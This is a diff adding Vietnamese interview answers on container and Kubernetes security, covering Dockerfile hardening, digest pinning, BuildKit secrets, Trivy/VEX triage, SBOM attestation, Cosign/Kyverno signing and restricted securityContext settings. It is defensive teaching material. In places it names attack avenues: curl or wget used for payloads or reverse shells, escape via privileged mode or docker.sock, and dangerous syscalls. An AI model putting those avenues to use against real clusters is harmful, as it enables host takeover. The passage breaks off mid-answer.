@@ -5,25 +5,155 @@ interviewQuestion:
       - index: 0
         question: "Bạn sẽ xây dựng mô hình mối đe dọa cho container xuyên suốt quá trình build, lưu trữ image và chạy workload như thế nào, đặc biệt khi các container dùng chung kernel với máy chủ?"
         knowledge: "Kiến trúc cô lập của container dựa trên Linux namespaces và cgroups cùng ranh giới chia sẻ kernel với host OS (nguy cơ container escape qua lỗi kernel hoặc cấu hình đặc quyền); các bề mặt tấn công xuyên vòng đời chuỗi cung ứng container gồm mã nguồn/dependency, quá trình build, container registry, orchestrator và runtime."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Khác với máy ảo có kernel riêng, container chỉ là các tiến trình Linux được cô lập bằng **namespaces** (tầm nhìn) và **cgroups** (tài nguyên) nhưng **dùng chung kernel với host OS**. Do đó, mô hình mối đe dọa (*threat model*) phải bao phủ toàn bộ vòng đời từ **build → registry → orchestrator → runtime**, đặc biệt kiểm soát ranh giới chia sẻ kernel để chặn leo thang đặc quyền (*container escape*).
+
+          ### 2. Kiến trúc cô lập & Bản đồ bề mặt tấn công xuyên vòng đời
+
+          | Giai đoạn | Bề mặt tấn công chính | Biện pháp kiểm soát cốt lõi |
+          | :--- | :--- | :--- |
+          | **1. Build & Code** | Base image giả mạo, dependency dính mã độc, lộ secret trong Dockerfile layer | Pin base image theo digest, multi-stage build, BuildKit secret mount, sinh SBOM |
+          | **2. Container Registry** | Ghi đè tag độc hại, lộ token `push`, đánh tráo image giữa CI và cluster | OIDC ngắn hạn, tag bất biến, ký image (Cosign) + SLSA provenance |
+          | **3. Orchestrator (K8s)** | Pod chạy `privileged`, lộ ServiceAccount token, thiếu NetworkPolicy | Pod Security Standards (`Restricted`), RBAC tối thiểu, Admission Controller |
+          | **4. Runtime & Kernel** | Khai thác syscall kernel chung để thoát ra host OS, đọc/sửa tệp nhạy cảm | Non-root user, drop Linux capabilities, seccomp `RuntimeDefault`, giám sát eBPF |
+
+          ### 3. Ví dụ minh họa
+
+          So sánh ranh giới cách ly giữa container thông thường và khi bị cấu hình sai:
+
+          ```text
+          [Container] ──syscall──▶ [Shared Linux Kernel] ──▶ [Host Hardware]
+              ├── Nếu drop CAP_SYS_ADMIN + seccomp + non-root -> syscall nguy hiểm bị chặn tại kernel
+              └── Nếu bật privileged: true / mount /var/run/docker.sock -> tiến trình thoát ra chiếm quyền host
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Container không phải là sandbox phần cứng:** Nếu chạy workload không đáng tin cậy (multi-tenant code của bên thứ ba), bản thân Docker/containerd tiêu chuẩn chưa đủ an toàn trước lỗ hổng zero-day của Linux kernel — cần cân nhắc **gVisor** (user-space kernel) hoặc **Kata Containers** (microVM).
+          * **Bẫy kinh điển:** Nhiều người nghĩ "chạy trong container là an toàn nên chạy UID `0` (root) cũng không sao", nhưng nếu xảy ra container escape hoặc mount nhầm thư mục host (`hostPath`), UID `0` trong container ánh xạ thẳng thành `root` trên host nếu chưa bật User Namespaces.
         readmeRelated:
           anchorList: []
       - index: 1
         question: "Khi rà soát Dockerfile của một dịch vụ, bạn đánh giá việc chọn base image, dùng multi-stage build, giảm gói cài đặt và chạy bằng người dùng không có quyền root theo những tiêu chí nào?"
         knowledge: "Nguyên tắc thu nhỏ bề mặt tấn công khi thiết kế Dockerfile: chọn base image tối giản và tin cậy (như distroless, alpine hoặc slim chính chủ), áp dụng multi-stage build để loại bỏ trình biên dịch/công cụ build khỏi image cuối, loại bỏ shell/package manager không cần thiết và cấu hình USER không phải root (non-root UID/GID) với quyền đọc/ghi tối thiểu."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Khi review Dockerfile dưới góc độ DevSecOps, tiêu chí cốt lõi là **giảm tối đa bề mặt tấn công (minimal attack surface)** và **đặc quyền tối thiểu**: dùng base image tối giản từ nguồn chính chủ, tách hoàn toàn môi trường biên dịch bằng **multi-stage build**, loại bỏ shell/trình quản lý gói thừa và ép chạy bằng **non-root UID** cố định.
+
+          ### 2. Bốn nhóm tiêu chí rà soát Dockerfile
+
+          | Tiêu chí | Đạt chuẩn (Khuyến nghị) | Dấu hiệu rủi ro (Cần sửa) |
+          | :--- | :--- | :--- |
+          | **Base Image** | Chính chủ (*Official/Verified*), tối giản (`distroless`, `ubi-micro`, `slim`/`alpine`), gắn digest | Image cộng đồng không rõ nguồn, dùng OS đầy đủ như `ubuntu:latest` |
+          | **Multi-stage Build** | Stage `builder` chứa JDK/Maven/GCC; stage `runtime` chỉ chép đúng file JAR/binary | Dùng 1 stage duy nhất mang theo compiler, `git`, `curl`, source code vào production |
+          | **Gói & Công cụ** | Không cài `curl`, `wget`, `bash`, `apt`/`apk` trong image cuối (đặc biệt `distroless`) | Cài thêm tool debug khiến kẻ tấn công dễ tải payload hoặc chạy reverse shell |
+          | **User & Quyền** | Khai báo `USER 10001:10001` (UID số > 10000), chỉ cấp quyền ghi ở thư mục tạm cần thiết | Không có chỉ thị `USER` (mặc định chạy `root` UID `0`) hoặc dùng `chmod 777` |
+
+          ### 3. Ví dụ minh họa
+
+          ```dockerfile
+          # Stage 1: Build artifact với đầy đủ công cụ biên dịch
+          FROM maven:3.9-eclipse-temurin-21 AS builder
+          WORKDIR /build
+          COPY pom.xml src/ ./
+          RUN mvn -B package -DskipTests
+
+          # Stage 2: Runtime distroless tối giản — không shell, không package manager, chạy non-root
+          FROM gcr.io/distroless/java21-debian12:nonroot@sha256:6b2a19d0...
+          WORKDIR /app
+          COPY --from=builder --chown=65532:65532 /build/target/app.jar /app/app.jar
+          USER 65532:65532
+          ENTRYPOINT ["java", "-jar", "/app/app.jar"]
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Trade-off của `distroless` khi debug sự cố:** Vì không có `/bin/sh` hay `curl`, khi cần chẩn đoán trên Kubernetes không nên quay về base image nặng mà dùng **`kubectl debug --profile=general`** để gắn *ephemeral debug container* tạm thời vào Pod.
+          * **Bẫy dùng tên user thay vì UID số (`USER appuser` vs `USER 10001`):** Trong Kubernetes khi bật `runAsNonRoot: true`, kubelet không phân giải tên user trong `/etc/passwd` trước khi khởi chạy; nếu Dockerfile chỉ ghi `USER appuser`, bạn bắt buộc phải khai báo thêm `runAsUser` dạng số ở SecurityContext nếu không Pod sẽ bị từ chối.
         readmeRelated:
           anchorList: []
       - index: 2
         question: "Bạn thiết kế quy trình cố định phiên bản image bằng digest và cập nhật base image ra sao để vừa tái lập được bản build vừa xử lý kịp thời bản vá bảo mật?"
         knowledge: "Phân biệt tag có thể thay đổi (mutable tag như latest hay v1) với SHA-256 content digest bất biến (immutable reference); cơ chế pin base image và image triển khai theo digest để bảo đảm tính tái lập (reproducibility) và chống giả mạo, kết hợp công cụ tự động tạo PR cập nhật digest và rebuild định kỳ khi có bản vá bảo mật CVE mới."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Để vừa **tái lập chính xác bản dựng** vừa **vá CVE kịp thời**, cần tách rời **tính bất biến tại thời điểm build/deploy** (bằng cách pin toàn bộ base image và deployment theo **`@sha256:` digest**) với **quy trình tự động làm mới digest định kỳ** qua Pull Request do bot tạo và kiểm thử lại.
+
+          ### 2. Cơ chế kết hợp Immutable Digest & Auto-update
+
+          * **Tại sao tag phiên bản (`21-jre-alpine`) vẫn chưa bất biến?**
+            * Nhà phát hành base image thường đẩy lại bản vá bảo mật vào cùng một tag (`21-jre-alpine` hôm nay khác tuần trước). Nếu không pin digest, hai lần build cùng một commit ở hai thời điểm khác nhau sẽ cho ra hai OS layer khác nhau.
+          * **Quy trình 3 bước cân bằng Reproducibility vs. Patching:**
+            1. **Pin Digest trong Dockerfile & GitOps:** Khai báo cặp `tag@sha256:...` để giữ khả năng đọc hiểu cho con người nhưng ép builder/runtime lấy đúng duy nhất nội dung theo hàm băm.
+            2. **Bot tự động theo dõi & mở PR (Renovate / Dependabot):** Hằng ngày/hằng tuần bot kiểm tra upstream registry; nếu tag gốc có digest mới (vá CVE nền), bot tự mở PR nâng chuỗi `sha256`.
+            3. **Rebuild theo lịch (Scheduled CI) + Gate tự động:** PR nâng digest chạy đầy đủ unit/integration test và CVE scan; khi xanh tự động merge và sinh phiên bản ứng dụng mới thay vì sửa âm thầm bản cũ.
+
+          ### 3. Ví dụ minh họa
+
+          Cấu trúc Dockerfile pin theo digest và cấu hình bot Renovate tự động giữ base image luôn mới:
+
+          ```dockerfile
+          # Renovate nhận diện định dạng <tag>@sha256:<digest> để tạo PR cập nhật digest khi có bản vá
+          FROM eclipse-temurin:21.0.5_11-jre-jammy@sha256:4d9a8c12e3b0f561...
+          ```
+
+          `renovate.json` — tự động kiểm tra digest base image và tạo PR mỗi tuần:
+
+          ```json
+          {
+            "extends": ["config:recommended"],
+            "docker": { "pinDigests": true },
+            "packageRules": [
+              { "matchDatasources": ["docker"], "schedule": ["every weekend"] }
+            ]
+          }
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Cẩn thận khi pin digest của image đa kiến trúc (`linux/amd64` vs `linux/arm64`):** Phải dùng digest của **OCI Image Index / Manifest List** (level trên cùng), không lấy nhầm digest của riêng kiến trúc `amd64`, nếu không developer dùng máy Apple Silicon (`arm64`) hoặc node ARM sẽ kéo sai/lỗi kiến trúc.
+          * **Đừng nhầm "reproducible build" là "không bao giờ đổi base image":** Một image ứng dụng không nhận thêm bản build vá nền suốt 6 tháng sẽ tích tụ hàng trăm CVE ở thư viện hệ điều hành; pin digest để *kiểm soát được sự thay đổi*, không phải để đóng băng bảo mật.
         readmeRelated:
           anchorList: []
       - index: 3
         question: "Nếu pipeline cần thông tin xác thực khi build và ứng dụng cần secrets lúc chạy, bạn sẽ cấp phát, giới hạn quyền và kiểm tra nguy cơ lộ secrets trong layer, log hoặc cấu hình container như thế nào?"
         knowledge: "Cơ chế lưu trữ bất biến của từng image layer (lệnh ARG, ENV hoặc COPY rồi xóa ở layer sau vẫn để lại dấu vết trong lịch sử image); kỹ thuật BuildKit secret mount (--mount=type=secret) cho bước build mà không ghi vào layer; và nguyên tắc cấp secrets lúc chạy qua volume tạm trong bộ nhớ (tmpfs), Kubernetes Secrets/External Secrets Operator kết hợp kiểm tra rò rỉ trong log và env."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Không bao giờ truyền secret qua `ARG`, `ENV` hay `COPY` trong Dockerfile vì mọi layer đều tồn tại vĩnh viễn trong lịch sử image (kể cả khi đã `rm` ở layer sau). Cần tách biệt: dùng **BuildKit `--mount=type=secret`** cho lúc build (không ghi vào layer) và cấp secret lúc chạy qua **volume tạm trong bộ nhớ (`tmpfs`) / Secrets Manager**, kèm quét rò rỉ tự động.
+
+          ### 2. Cơ chế cấp phát theo 2 pha & Kiểm tra rò rỉ
+
+          * **Pha Build-time (Truy cập private Maven/npm registry trong lúc build):**
+            * **Phản mẫu cần tránh:** `ARG NPM_TOKEN` (lưu rõ trong `docker history` / image config JSON) hoặc `COPY .npmrc` rồi `RUN rm .npmrc` (dữ liệu vẫn nằm nguyên trong tar blob của layer trước đó).
+            * **Giải pháp chuẩn:** Dùng **Docker BuildKit secret mount** — mount file secret tạm thời vào RAM chỉ trong đúng một lệnh `RUN` rồi tự gỡ ngay khi lệnh kết thúc, không để lại dấu vết ở bất kỳ layer nào.
+          * **Pha Runtime (DB password, API key khi container chạy):**
+            * Không bake secret vào image; nạp lúc khởi chạy từ **Kubernetes Secrets / External Secrets Operator / Vault Agent** dạng **file mount trên `tmpfs`** (chỉ nằm trên RAM, quyền `0400`) thay vì biến môi trường `ENV` (dễ lộ qua `/proc/<pid>/environ`, crash dump hoặc lệnh `kubectl describe`).
+
+          ### 3. Ví dụ minh họa
+
+          Dùng BuildKit secret mount để tải gói từ private registry mà không lưu token vào image:
+
+          ```dockerfile
+          # syntax=docker/dockerfile:1.7
+          FROM node:20-slim AS builder
+          WORKDIR /app
+          COPY package.json package-lock.json ./
+          # Secret chỉ tồn tại trong RAM tại bước npm ci, biến mất hoàn toàn khỏi mọi layer
+          RUN --mount=type=secret,id=npmrc,target=/root/.npmrc npm ci --omit=dev
+          ```
+
+          Lệnh chạy trong CI: `DOCKER_BUILDKIT=1 docker build --secret id=npmrc,src=$HOME/.npmrc -t app:1.0 .`
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Kiểm tra rò rỉ sau build & khi chạy:** Chạy các công cụ như **Trivy**, **Gitleaks** hoặc `docker history --no-trunc` trực tiếp trên image đầu ra để bảo đảm không có token/key lọt vào filesystem hoặc metadata JSON; trên runtime cần cấu hình *log masking/redaction* ở tầng ứng dụng hoặc log collector (Fluent Bit/Vector).
+          * **Bẫy phổ biến:** Nghĩ rằng dùng *multi-stage build* thì truyền `ARG TOKEN` ở stage 1 sẽ an toàn vì stage 2 không có; thực tế tuy stage cuối sạch hơn nếu không `COPY` sang, nhưng nếu dùng nhầm `ENV` hoặc nếu layer trung gian được cache đẩy lên registry làm build cache (`--cache-to`), secret vẫn có thể bị lộ.
         readmeRelated:
           anchorList: []
   - groupID: 2
@@ -32,19 +162,137 @@ interviewQuestion:
       - index: 0
         question: "Khi công cụ quét image báo nhiều lỗ hổng ở cả thư viện ứng dụng và gói hệ điều hành, bạn sẽ xác minh kết quả, ưu tiên khắc phục và thiết lập điều kiện chặn phát hành ra sao?"
         knowledge: "Phương pháp phân loại và ưu tiên lỗ hổng (vulnerability triage): đánh giá CVSS kết hợp EPSS, KEV, trạng thái bản vá (fixed version available), khả năng tiếp cận (reachability) và ngữ cảnh phơi nhiễm của container; phân biệt kết quả dương tính giả bằng VEX; và thiết kế cổng kiểm soát (quality gate) theo ngưỡng nghiêm trọng với ngoại lệ có thời hạn (time-bound exception)."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Không xử lý lỗ hổng chỉ dựa vào điểm **CVSS** thuần túy vì dễ gây quá tải cảnh báo (*alert fatigue*) hoặc chặn nhầm các lỗi chưa có bản vá/không thể khai thác. Thay vào đó, cần ưu tiên khắc phục theo ngữ cảnh rủi ro thực tế (**CVSS + KEV/EPSS + trạng thái bản vá + reachability**), lọc dương tính giả qua **VEX**, và thiết lập cổng chặn phát hành kèm ngoại lệ có thời hạn (*time-bound exception*).
+
+          ### 2. Ma trận phân loại ưu tiên & Thiết kế Quality Gate
+
+          | Yếu tố đánh giá | Ý nghĩa trong quyết định ưu tiên (Triage) |
+          | :--- | :--- |
+          | **Fixed Version Available** | Ưu tiên vá ngay những CVE đã có bản sửa (`fixed in ...`); nếu chưa có bản vá, chuyển sang biện pháp giảm thiểu (WAF, seccomp, network isolation) |
+          | **KEV & EPSS** | Lỗ hổng nằm trong danh mục **CISA KEV** (đang bị khai thác ngoài thực tế) hoặc có điểm xác suất khai thác **EPSS** cao phải được nâng lên mức khẩn cấp |
+          | **Reachability & Exposure** | Container nhận traffic trực tiếp từ Internet hoặc thư viện bị gọi trong runtime thực tế nguy hiểm hơn nhiều so với gói cài thừa không bao giờ thực thi |
+          | **VEX (Vulnerability Exploitability eXchange)** | Tài liệu chứng minh có cấu trúc giải thích vì sao một CVE không ảnh hưởng tới sản phẩm (ví dụ hàm lỗi bị loại bỏ khi biên dịch) để triệt tiêu cảnh báo giả |
+
+          * **Thiết kế cổng chặn phát hành (CI/CD Quality Gate):**
+            * **Chặn cứng (Fail build):** `CRITICAL` hoặc `HIGH` **đã có bản vá (`fixed`)**, hoặc bất kỳ CVE nào thuộc **CISA KEV**.
+            * **Cảnh báo & theo dõi SLA:** `MEDIUM`/`LOW` hoặc CVE `HIGH` chưa có bản vá từ nhà cung cấp (tạo ticket theo dõi).
+            * **Ngoại lệ có kiểm soát (Time-bound Exception):** Nếu buộc phải cho qua tạm thời, yêu cầu Security phê duyệt bằng `.trivyignore` / VEX file gắn rõ lý do và **ngày hết hạn (`expDate`)** tự động tái kích hoạt chặn.
+
+          ### 3. Ví dụ minh họa
+
+          Lệnh quét trong CI tách riêng điều kiện chặn cho CVE đã có bản vá và bỏ qua các CVE đã được VEX/tạm miễn trừ có thời hạn:
+
+          ```bash
+          # Chỉ fail pipeline nếu tồn tại CRITICAL/HIGH ĐÃ CÓ bản vá (tránh chặn mù quáng lỗi unfixed)
+          trivy image \
+            --ignore-unfixed \
+            --severity CRITICAL,HIGH \
+            --exit-code 1 \
+            --vex ./security/app.vex.json \
+            "registry.example.com/staging/api-gateway@sha256:4a7c91e0..."
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Bẫy đặt ngưỡng `CRITICAL = fail` không phân biệt `unfixed`:** Nếu một gói OS nền (như `openssl`) vừa công bố CVE nhưng bản phân phối Linux chưa phát hành patch, việc chặn cứng mù quáng sẽ làm tê liệt toàn bộ pipeline deploy hotfix khẩn cấp của mọi đội phát triển.
+          * **Quên quét định kỳ sau khi đã push lên registry:** Một image hôm nay `0 CVE` có thể trở thành `5 CRITICAL` vào ngày mai khi NVD/GHSA cập nhật lỗ hổng mới; bắt buộc bật **continuous scanning** ngay trong container registry kết hợp với quét trong CI.
         readmeRelated:
           anchorList: []
       - index: 1
         question: "Bạn sẽ tạo, lưu và kiểm chứng SBOM của một image như thế nào để truy vết thành phần dễ bị ảnh hưởng khi xuất hiện lỗ hổng mới sau khi đã triển khai?"
         knowledge: "Khái niệm Software Bill of Materials (SBOM) theo chuẩn SPDX và CycloneDX liệt kê các gói OS và thư viện ứng dụng (PURL/CPE) bên trong image; quy trình tạo SBOM tự động trong CI, ký chứng thực (attestation) và gắn liền vào image digest trong registry (OCI referrer/artifact) để đối chiếu nhanh với cơ sở dữ liệu CVE khi phát sinh zero-day sau triển khai."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          **SBOM** là bảng kê khai toàn bộ thành phần phần mềm (gói OS và thư viện ứng dụng kèm mã định danh chuẩn **PURL/CPE**) bên trong container image theo chuẩn **CycloneDX** hoặc **SPDX**. Quy trình chuẩn là sinh SBOM tự động ngay sau bước build image trong CI, **ký chứng thực** và gắn trực tiếp vào **digest của image trong registry** qua OCI Referrer để khi có zero-day mới chỉ cần truy vấn SBOM mà không phải giải nén hay build lại image.
+
+          ### 2. Cơ chế tạo, lưu giữ gắn Digest & Truy vết Zero-day
+
+          * **Tại sao phải gắn SBOM vào Image Digest trong Registry?**
+            * Nếu lưu SBOM thành file rời ở S3 hoặc thư mục log CI theo tên `:v1.2`, khi image rebuild hoặc promote, SBOM rất dễ bị thất lạc hoặc lệch phiên bản.
+            * Lưu dưới dạng **OCI Referrer / Cosign Attestation** liên kết chặt với `sha256` của image bảo đảm 1 image luôn đi kèm đúng 1 SBOM bất biến, và khi promote image từ staging sang prod thì SBOM tự động đi theo.
+          * **Quy trình truy vết khi phát sinh lỗ hổng mới sau triển khai:**
+            1. Quét định kỳ chính các SBOM đã lưu (trong Dependency-Track hoặc bằng CLI `grype sbom:...`) đối chiếu cơ sở dữ liệu CVE mới nhất.
+            2. Tìm tất cả SBOM chứa **PURL** bị ảnh hưởng (ví dụ `pkg:apk/alpine/openssl@3.1.4-r1`).
+            3. Từ digest gắn với các SBOM đó, đối chiếu với danh sách `imageID` đang chạy thật trên cluster để khoanh vùng chính xác workload cần vá.
+
+          ### 3. Ví dụ minh họa
+
+          Sinh CycloneDX SBOM từ image, ký attestation gắn theo digest và quét lại khi có CVE mới:
+
+          ```bash
+          IMG="registry.example.com/prod/payment@sha256:9f8a12bc4d..."
+
+          # 1. Sinh SBOM chuẩn CycloneDX JSON bao gồm cả OS packages + Java/Node libraries
+          syft "$IMG" -o cyclonedx-json=sbom.cdx.json
+
+          # 2. Ký và đính kèm SBOM trực tiếp vào digest image trong OCI registry
+          cosign attest --yes --predicate sbom.cdx.json --type cyclonedx "$IMG"
+
+          # 3. Kiểm chứng chữ ký SBOM trước khi dùng để điều tra zero-day
+          cosign verify-attestation --type cyclonedx \
+            --certificate-oidc-issuer "https://token.actions.githubusercontent.com" \
+            --certificate-identity-regexp "^https://github.com/example-org/" "$IMG"
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Bẫy "SBOM giả tạo / không được ký":** Một SBOM không có chữ ký số có thể bị chỉnh sửa che giấu thư viện lỗi; vì vậy bước **verify attestation** giúp xác nhận bảng kê khai đúng thực sự do CI tạo ra từ chính image digest đang chạy.
+          * **Độ phủ (Completeness) của SBOM:** Nếu ứng dụng dùng binary biên dịch tĩnh (Go, Rust) bị strip debug symbols hoặc chép tệp `.jar` thủ công ngoài trình quản lý gói, công cụ quét OS thuần túy có thể bỏ sót; nên sinh và hợp nhất thông tin từ giai đoạn build (BuildKit `--sbom=true` hoặc lockfile) kết hợp quét layer image.
         readmeRelated:
           anchorList: []
       - index: 2
         question: "Bạn bảo vệ container registry và kiểm soát tính toàn vẹn image bằng xác thực, phân quyền, chính sách tag và xác minh chữ ký hoặc nguồn gốc artifact trước khi triển khai như thế nào?"
         knowledge: "Kiểm soát bảo mật Container Registry gồm xác thực ngắn hạn (OIDC/workload identity thay cho static token), phân quyền tách biệt push với pull, tag immutability ngăn ghi đè tag đã phát hành và mạng riêng/TLS; kết hợp ký image và chứng thực nguồn gốc build (Cosign, Sigstore, SLSA provenance) rồi xác minh chữ ký bằng Admission Controller trước khi cho phép chạy."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Bảo vệ container registry là kết hợp **kiểm soát truy cập đầu vào** (xác thực ngắn hạn qua OIDC, RBAC tách quyền `push`/`pull`, `tag immutability`, mạng riêng/TLS) với **chống giả mạo đầu ra** thông qua **ký image (Cosign/Sigstore)**, gắn **SLSA provenance** và ép **Admission Controller** kiểm tra chữ ký trước khi Pod được phép chạy.
+
+          ### 2. Bốn lớp phòng vệ Container Registry & Tính toàn vẹn
+
+          | Lớp kiểm soát | Cơ chế triển khai cụ thể | Rủi ro được ngăn chặn |
+          | :--- | :--- | :--- |
+          | **1. Xác thực & Phân quyền** | Dùng **OIDC / Workload Identity** cấp token ngắn hạn cho CI; tách quyền: chỉ CI release có quyền `push`, cluster runtime chỉ có quyền `pull` | Lộ tài khoản admin tĩnh (long-lived PAT/password) dùng để đẩy image độc hại |
+          | **2. Chính sách lưu trữ & Mạng** | Bật **Tag Immutability** cho kho release/prod; truy cập qua Private Endpoint/mTLS; bật quét CVE tự động | Ghi đè tag `:v1.2.0` bằng mã độc hoặc nghe lén/MITM đường truyền |
+          | **3. Ký & Provenance (CI)** | Dùng **Cosign** ký manifest digest (keyless OIDC hoặc KMS key) và đính kèm **SLSA Provenance** (truy về repo, commit SHA, job ID) | Ai đó đẩy lén image build từ máy cá nhân vào registry dù có quyền ghi |
+          | **4. Xác minh tại Runtime** | **Admission Controller** (Kyverno, Sigstore Policy Controller) chặn mọi Pod kéo image chưa ký, sai `issuer`/`identity` hoặc dùng tag mutable | Kẻ tấn công vượt qua registry hoặc sửa manifest K8s để chạy image ngoài luồng |
+
+          ### 3. Ví dụ minh họa
+
+          Chính sách Kyverno `ClusterPolicy` ép mọi Pod trong namespace production phải có image đã được ký bởi workflow CI chính thức:
+
+          ```yaml
+          apiVersion: kyverno.io/v1
+          kind: ClusterPolicy
+          metadata:
+            name: verify-prod-image-signature
+          spec:
+            validationFailureAction: Enforce
+            rules:
+              - name: check-cosign-signature
+                match:
+                  any:
+                    - resources:
+                        kinds: ["Pod"]
+                        namespaces: ["production"]
+                verifyImages:
+                  - imageReferences: ["registry.example.com/prod/*"]
+                    mutateDigest: true
+                    attestors:
+                      - entries:
+                          - keyless:
+                              issuer: "https://token.actions.githubusercontent.com"
+                              subject: "https://github.com/example-org/*/.github/workflows/release.yml@refs/tags/*"
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Chú ý thuộc tính `mutateDigest: true`:** Nếu policy chỉ kiểm tra chữ ký theo tag rồi giữ nguyên tag trong Pod spec, node vẫn có thể kéo nhầm bản khác nếu tag đổi sau đó; `mutateDigest: true` giúp Admission Controller tự thay tag thành `@sha256:...` đã được xác minh ngay lúc tạo Pod.
+          * **Tránh phụ thuộc tuyệt đối vào dịch vụ Rekor/Fulcio public trong mạng air-gapped:** Với môi trường cô lập hoặc đòi hỏi SLA cao, nên ký bằng khóa **KMS/HSM nội bộ** của doanh nghiệp hoặc triển khai Sigstore nội bộ thay vì gọi ra Internet lúc cluster khởi tạo Pod.
         readmeRelated:
           anchorList: []
   - groupID: 3
@@ -53,19 +301,134 @@ interviewQuestion:
       - index: 0
         question: "Bạn sẽ lựa chọn và kiểm thử các giới hạn Linux capabilities, seccomp, quyền ghi filesystem và đặc quyền tiến trình như thế nào để giảm tác động nếu ứng dụng trong container bị chiếm quyền?"
         knowledge: "Các lớp gia cố kernel cho tiến trình container: xóa toàn bộ Linux capabilities (drop ALL) và chỉ cấp lại tối thiểu nếu thực sự cần; đặt allowPrivilegeEscalation: false, runAsNonRoot: true và readOnlyRootFilesystem: true (dùng emptyDir cho thư mục tạm cần ghi); và áp dụng seccomp profile (như RuntimeDefault) hoặc AppArmor/SELinux để chặn syscall nguy hiểm."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Để giảm thiểu thiệt hại (*blast radius*) nếu tiến trình ứng dụng bị chiếm quyền (RCE), cần áp dụng **phòng vệ đa lớp ngay ở mức kernel**: chạy **non-root**, xóa sạch **Linux capabilities (`drop ALL`)**, chặn leo thang đặc quyền (`allowPrivilegeEscalation: false`), khóa filesystem chỉ đọc (**`readOnlyRootFilesystem: true`**) và giới hạn syscall qua **seccomp (`RuntimeDefault`)** hoặc AppArmor/SELinux.
+
+          ### 2. Bốn lớp gia cố Kernel & Quy trình kiểm thử an toàn
+
+          | Lớp bảo vệ | Cơ chế hạn chế kẻ tấn công sau RCE | Cách xử lý khi app cần ngoại lệ |
+          | :--- | :--- | :--- |
+          | **Capabilities (`drop: ["ALL"]`)** | Tước bỏ toàn bộ quyền hạt nhân mặc định (như `CAP_NET_RAW` dùng để sniff/spoof gói tin) | Chỉ cấp lại đúng quyền tối thiểu (ví dụ `CAP_NET_BIND_SERVICE` nếu buộc bind port <1024) |
+          | **No Privilege Escalation & Non-root** | `allowPrivilegeEscalation: false` (đặt `no_new_privs` ở kernel) chặn mọi binary có cờ SUID/SGID xin thêm quyền | Không dùng SUID binary; giữ UID/GID > 10000 cố định |
+          | **Read-Only Root Filesystem** | `readOnlyRootFilesystem: true` ngăn attacker ghi webshell, tải binary hay sửa file cấu hình | Gắn `emptyDir` (có `sizeLimit`) riêng cho `/tmp`, `/var/run` hoặc thư mục log cần ghi |
+          | **Seccomp / MAC (AppArmor, SELinux)** | `seccompProfile: RuntimeDefault` chặn ~40+ syscall nguy hiểm (`ptrace`, `kexec_load`, `mount`, `bpf`) | Ghi profile seccomp tùy chỉnh ở staging bằng **Inspector Gadget / OCI Seccomp hook** trước khi Enforce |
+
+          * **Quy trình kiểm thử để không làm sập ứng dụng:** Áp dụng trước ở môi trường staging, chạy đầy đủ test chức năng + E2E và theo dõi log từ chối (`EPERM`/`EROFS` hoặc audit log seccomp/AppArmor) để xác định đúng thư mục cần `emptyDir` hay capability tối thiểu.
+
+          ### 3. Ví dụ minh họa
+
+          `SecurityContext` chuẩn Restricted cho một container dịch vụ web trong Kubernetes:
+
+          ```yaml
+          securityContext:
+            runAsNonRoot: true
+            runAsUser: 10001
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: ["ALL"]
+            seccompProfile:
+              type: RuntimeDefault
+          volumeMounts:
+            - name: tmp-dir
+              mountPath: /tmp
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Bẫy quên `emptyDir` khi bật `readOnlyRootFilesystem: true`:** Nhiều ứng dụng Java/Python/Nginx mặc định ghi file tạm vào `/tmp` hoặc `/var/cache/nginx`; bật `readOnlyRootFilesystem` mà không mount `emptyDir` sẽ làm Pod crash ngay khi khởi động (`Read-only file system`).
+          * **`seccompProfile: RuntimeDefault` không bật mặc định trên Kubernetes bản cũ hoặc khi thiếu annotation:** Phải khai báo tường minh trong Pod/Container `securityContext` (trên K8s hiện đại có thể bật feature/enforce qua Pod Security Standards `Restricted`).
         readmeRelated:
           anchorList: []
       - index: 1
         question: "Khi một Pod Kubernetes yêu cầu privileged mode hoặc mount đường dẫn của host, bạn sẽ đánh giá rủi ro và áp dụng Pod Security Standards cùng cơ chế kiểm tra chính sách như thế nào?"
         knowledge: "Rủi ro leo thang đặc quyền và thoát khỏi container khi bật privileged: true, hostPath, hostNetwork, hostPID hoặc hostIPC; ba cấp độ Pod Security Standards (Privileged, Baseline, Restricted) của Kubernetes và chế độ thực thi (enforce, audit, warn) qua Pod Security Admission, kết hợp Policy-as-Code (Kyverno/OPA Gatekeeper) để chặn cấu hình vi phạm và quản lý ngoại lệ có kiểm duyệt."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Yêu cầu `privileged: true` hoặc `hostPath` là **rủi ro nghiêm trọng nhất trong Kubernetes** vì chúng phá vỡ hoàn toàn ranh giới cô lập của container và cho phép chiếm toàn bộ node chủ. Cần đánh giá bắt buộc tính cần thiết, áp dụng **Pod Security Standards (PSS)** theo lộ trình `warn/audit → enforce` qua **Pod Security Admission (PSA)**, và dùng **Policy-as-Code (Kyverno/OPA Gatekeeper)** để kiểm soát ngoại lệ chi tiết.
+
+          ### 2. Đánh giá rủi ro & Mô hình Pod Security Standards (PSS)
+
+          * **Vì sao các cờ Host-level đặc biệt nguy hiểm?**
